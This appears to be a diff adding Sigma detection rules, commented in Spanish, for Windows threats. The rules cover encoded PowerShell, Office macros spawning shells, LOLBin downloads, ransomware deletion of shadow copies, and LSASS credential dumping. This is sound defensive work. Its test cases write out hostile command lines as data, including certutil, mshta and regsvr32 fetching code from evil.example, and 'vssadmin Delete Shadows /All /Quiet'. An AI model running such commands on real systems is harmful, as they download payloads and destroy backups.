@@ -1,0 +1,208 @@
+# Reglas de creación de procesos. Sirven para Sysmon (EventID 1) y para la
+# auditoría nativa de Windows (4688, con "Incluir línea de comandos" activado):
+# las dos dejan Image, ParentImage y CommandLine con los nombres de Sigma.
+title: PowerShell con comando codificado
+id: 0b6a1d52-6a3e-4f0c-9e1a-1f6c2d7d0070
+description: Los atacantes ocultan los comandos de PowerShell en base64 con -EncodedCommand.
+status: stable
+level: high
+tags:
+    - attack.execution
+    - attack.t1059.001
+    - attack.defense_evasion
+    - attack.t1027
+logsource:
+    product: windows
+    category: process_creation
+detection:
+    powershell:
+        Image|endswith:
+            - '\powershell.exe'
+            - '\pwsh.exe'
+    codificado:
+        CommandLine|contains:
+            - ' -e '
+            - ' -en '
+            - ' -enc '
+            - ' -ec '
+            - '-encodedcommand'
+    condition: powershell and codificado
+fields:
+    - CommandLine
+tests:
+    match:
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -NoP -W hidden -Enc SQBFAFgA'}
+    nomatch:
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe -File backup.ps1'}
+        - {log.product: windows, log.category: process_creation, Image: 'C:\tools\encoder.exe', CommandLine: 'encoder.exe -enc x'}
+---
+title: Office ejecuta una consola o un script
+id: 0b6a1d52-6a3e-4f0c-9e1a-1f6c2d7d0071
+description: Word, Excel u Outlook lanzando cmd, PowerShell o intérpretes de scripts suele ser una macro maliciosa.
+status: stable
+level: high
+tags:
+    - attack.initial_access
+    - attack.t1566.001
+    - attack.execution
+    - attack.t1204.002
+logsource:
+    product: windows
+    category: process_creation
+detection:
+    office:
+        ParentImage|endswith:
+            - '\winword.exe'
+            - '\excel.exe'
+            - '\powerpnt.exe'
+            - '\outlook.exe'
+            - '\msaccess.exe'
+            - '\onenote.exe'
+    hijo:
+        Image|endswith:
+            - '\cmd.exe'
+            - '\powershell.exe'
+            - '\pwsh.exe'
+            - '\wscript.exe'
+            - '\cscript.exe'
+            - '\mshta.exe'
+            - '\rundll32.exe'
+            - '\regsvr32.exe'
+            - '\certutil.exe'
+    condition: office and hijo
+fields:
+    - ParentImage
+    - CommandLine
+tests:
+    match:
+        - {log.product: windows, log.category: process_creation, ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE', Image: 'C:\Windows\System32\cmd.exe'}
+    nomatch:
+        - {log.product: windows, log.category: process_creation, ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\cmd.exe'}
+---
+title: Descarga o ejecución remota con binarios de Windows (LOLBins)
+id: 0b6a1d52-6a3e-4f0c-9e1a-1f6c2d7d0072
+description: certutil, bitsadmin, mshta, regsvr32 o rundll32 usados para bajar o ejecutar código remoto.
+status: stable
+level: high
+tags:
+    - attack.defense_evasion
+    - attack.t1218
+    - attack.command_and_control
+    - attack.t1105
+logsource:
+    product: windows
+    category: process_creation
+detection:
+    lolbin_certutil:
+        Image|endswith: '\certutil.exe'
+        CommandLine|contains:
+            - 'urlcache'
+            - 'verifyctl'
+    lolbin_bitsadmin:
+        Image|endswith: '\bitsadmin.exe'
+        CommandLine|contains: '/transfer'
+    lolbin_mshta:
+        Image|endswith: '\mshta.exe'
+        CommandLine|contains:
+            - 'http://'
+            - 'https://'
+            - 'javascript:'
+            - 'vbscript:'
+    lolbin_regsvr32:
+        Image|endswith: '\regsvr32.exe'
+        CommandLine|contains:
+            - '/i:http'
+            - '-i:http'
+            - 'scrobj.dll'
+    lolbin_rundll32:
+        Image|endswith: '\rundll32.exe'
+        CommandLine|contains: 'javascript:'
+    condition: 1 of lolbin_*
+fields:
+    - CommandLine
+tests:
+    match:
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -urlcache -split -f http://evil.example/a.exe a.exe'}
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta https://evil.example/x.hta'}
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll'}
+    nomatch:
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -hashfile a.iso SHA256'}
+---
+title: Borrado de copias de seguridad de Windows (ransomware)
+id: 0b6a1d52-6a3e-4f0c-9e1a-1f6c2d7d0073
+description: Borrar las shadow copies o el catálogo de copias es típico del ransomware justo antes de cifrar.
+status: stable
+level: critical
+tags:
+    - attack.impact
+    - attack.t1490
+logsource:
+    product: windows
+    category: process_creation
+detection:
+    vssadmin:
+        Image|endswith: '\vssadmin.exe'
+        CommandLine|contains|all:
+            - 'delete'
+            - 'shadows'
+    wmic:
+        Image|endswith: '\wmic.exe'
+        CommandLine|contains|all:
+            - 'shadowcopy'
+            - 'delete'
+    wbadmin:
+        Image|endswith: '\wbadmin.exe'
+        CommandLine|contains|all:
+            - 'delete'
+            - 'catalog'
+    bcdedit:
+        Image|endswith: '\bcdedit.exe'
+        CommandLine|contains: 'recoveryenabled no'
+    condition: 1 of them
+fields:
+    - CommandLine
+tests:
+    match:
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin.exe Delete Shadows /All /Quiet'}
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic shadowcopy delete'}
+    nomatch:
+        - {log.product: windows, log.category: process_creation, Image: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin list shadows'}
+---
+title: Acceso a la memoria de LSASS (robo de credenciales)
+id: 0b6a1d52-6a3e-4f0c-9e1a-1f6c2d7d0074
+description: Un proceso abre lsass.exe para leer su memoria (mimikatz, procdump...). Requiere Sysmon con EventID 10.
+status: experimental
+level: high
+tags:
+    - attack.credential_access
+    - attack.t1003.001
+logsource:
+    product: windows
+    category: process_access
+detection:
+    selection:
+        TargetImage|endswith: '\lsass.exe'
+        GrantedAccess:
+            - '0x1010'
+            - '0x1410'
+            - '0x147a'
+            - '0x1438'
+            - '0x143a'
+            - '0x1fffff'
+    filter_sistema:
+        SourceImage|endswith:
+            - '\MsMpEng.exe'
+            - '\wininit.exe'
+            - '\csrss.exe'
+            - '\svchost.exe'
+            - '\lsm.exe'
+            - '\MRT.exe'
+    condition: selection and not filter_sistema
+fields:
+    - SourceImage
+    - GrantedAccess
+tests:
+    match:
+        - {log.product: windows, log.category: process_access, TargetImage: 'C:\Windows\system32\lsass.exe', SourceImage: 'C:\Users\ana\Downloads\mimikatz.exe', GrantedAccess: '0x1010'}
+    nomatch:
+        - {log.product: windows, log.category: process_access, TargetImage: 'C:\Windows\system32\lsass.exe', SourceImage: 'C:\ProgramData\Microsoft\Windows Defender\Platform\4.18\MsMpEng.exe', GrantedAccess: '0x1410'}
